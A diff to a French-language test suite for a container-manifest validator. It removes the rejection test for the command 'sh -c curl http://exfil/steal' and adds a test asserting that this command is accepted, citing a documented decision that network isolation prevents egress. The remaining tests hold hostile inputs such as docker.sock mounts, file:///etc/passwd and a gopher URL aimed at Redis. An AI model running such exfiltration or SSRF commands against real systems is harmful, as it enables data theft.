@@ -282,8 +282,15 @@ class D04ConfinementComposeTests(TestCase):
 class D05ManifesteDangereuxTests(SimpleTestCase):
     """`valider()` doit refuser catégoriquement (`ManifesteInvalide`) les
     manifestes dangereux : volumes `/var/run/docker.sock`, `/etc`, `/proc`,
-    commande `sh -c curl…`, schémas `file://` et `gopher://`. Seuls `postgres://`
-    et des chemins non sensibles sont acceptés."""
+    schémas `file://` et `gopher://`. Seuls `postgres://` et des chemins non
+    sensibles sont acceptés.
+
+    Décision D-05c (2026-12-01, `BUGS_ET_CORRECTIFS_SECURITE.md`) : la commande
+    n'est **pas** filtrée. L'image appartient à l'éditeur tiers, qui y place
+    déjà le code qu'il veut ; le réseau `internal` empêche toute sortie (A-05) ;
+    et `ha-lab/app-multi` démarre légitimement par `/bin/sh -c`. Le cas
+    « commande sh -c curl » est donc passé de la liste des refus à un test
+    d'acceptation explicite."""
 
     def _cas(self):
         def avec(**modif):
@@ -294,7 +301,6 @@ class D05ManifesteDangereuxTests(SimpleTestCase):
             'volume docker.sock': avec(volumes=[{'nom': 'sock', 'chemin': '/var/run/docker.sock'}]),
             'volume /etc': avec(volumes=[{'nom': 'etc', 'chemin': '/etc'}]),
             'volume /proc': avec(volumes=[{'nom': 'proc', 'chemin': '/proc'}]),
-            'commande sh -c curl': avec(commande=['sh', '-c', 'curl http://exfil/steal']),
             'schema file://': avec(base_de_donnees={'variables': {'DATABASE_URL': 'file:///etc/passwd'}}),
             'schema gopher://': avec(base_de_donnees={'variables': {'DATABASE_URL': 'gopher://127.0.0.1:6379/_INFO'}}),
         }
@@ -308,6 +314,11 @@ class D05ManifesteDangereuxTests(SimpleTestCase):
             except ManifesteInvalide:
                 pass  # refusé : conforme à l'attendu
         self.assertEqual(acceptes, [], f"manifestes dangereux ACCEPTÉS : {acceptes}")
+
+    def test_commande_shell_acceptee_decision_d05c(self):
+        m = json.loads(json.dumps(MANIFESTE_APP))
+        m['commande'] = ['sh', '-c', 'curl http://exfil/steal']
+        self.assertEqual(valider(m)['commande'], ['sh', '-c', 'curl http://exfil/steal'])
 
     def test_manifeste_sain_accepte(self):
         # Contrôle positif : le manifeste conforme (postgres:// + /data) passe.
